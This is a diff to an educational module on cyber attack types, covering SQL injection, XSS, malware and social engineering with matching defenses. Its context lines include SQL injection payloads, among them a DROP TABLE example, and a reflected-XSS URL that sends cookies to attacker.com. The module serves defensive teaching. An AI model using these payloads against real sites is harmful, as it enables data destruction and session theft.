@@ -1,8 +1,10 @@
 # Types of cyber attacks
 
+> Objectives: recognize injections, XSS, the main types of malware and social engineering, and know the matching defenses.
+
 Knowing attack techniques is essential to know how to defend. This module covers the most widespread and dangerous attacks.
 
-## Injections: OWASP #1
+## Injections: a classic OWASP Top 10 risk
 
 Injection attacks happen when unvalidated data is sent to an interpreter (SQL, shell, LDAP). The best known is SQL injection.
 
@@ -22,9 +24,11 @@ username = ' OR '1'='1
 username = '; DROP TABLE users; --
 ```
 
+The destructive payload only works if the database driver accepts several statements in one call. Many drivers refuse it (the Python SQLite driver does, for instance), but the first payload needs no such feature, so never rely on this.
+
 ### Defense: prepared statements
 
-The only effective defense is to never concatenate user data into an SQL query.
+The reliable defense is to never concatenate user data into an SQL query.
 
 ```php
 // PHP PDO — prepared statement
@@ -43,7 +47,7 @@ $stmt->execute([$username]);
 
 ## XSS: Cross-Site Scripting
 
-XSS allows malicious JavaScript to be injected into a web page viewed by other users. It is the main vector for session theft and phishing.
+XSS allows malicious JavaScript to be injected into a web page viewed by other users. It is a common vector for session theft and phishing.
 
 ### Reflected XSS
 
@@ -55,7 +59,7 @@ https://site.com/search?q=<script>document.location='http://attacker.com/steal?c
 
 ### Stored (persistent) XSS
 
-The script is stored in the database and runs for every visitor. The most dangerous kind.
+The script is stored in the database and runs for every visitor. Often the most dangerous kind.
 
 ### XSS defenses
 
@@ -63,7 +67,7 @@ The script is stored in the database and runs for every visitor. The most danger
 // ✅ Safe — textContent encodes automatically
 element.textContent = userInput;
 
-// ❌ Dangerous — innerHTML runs scripts
+// ❌ Dangerous — innerHTML parses markup (an <img onerror=...> runs code)
 element.innerHTML = userInput;
 ```
 
@@ -102,7 +106,7 @@ A network of infected machines controlled by a C2 (Command and Control) server. 
 
 ## Social engineering
 
-Most successful attacks involve a social engineering component. Humans are still the weakest link.
+Many successful attacks involve a social engineering component. Humans are still the weakest link.
 
 ### Phishing
 
@@ -177,6 +181,13 @@ A script kept on the server and served to everyone is stored (persistent) XSS.
 Where does the script live?
 ```
 
+
+## Key takeaways: attacks
+
+- Keep data and code apart: prepared statements stop SQL injection.
+- Treat user input as text, never as HTML; add a CSP and `HttpOnly` cookies against XSS.
+- A worm spreads on its own and ransomware encrypts files: patches and offline backups limit both.
+- Many attacks target people: verify identities and enable MFA.
 
 ## Quiz: attacks
 
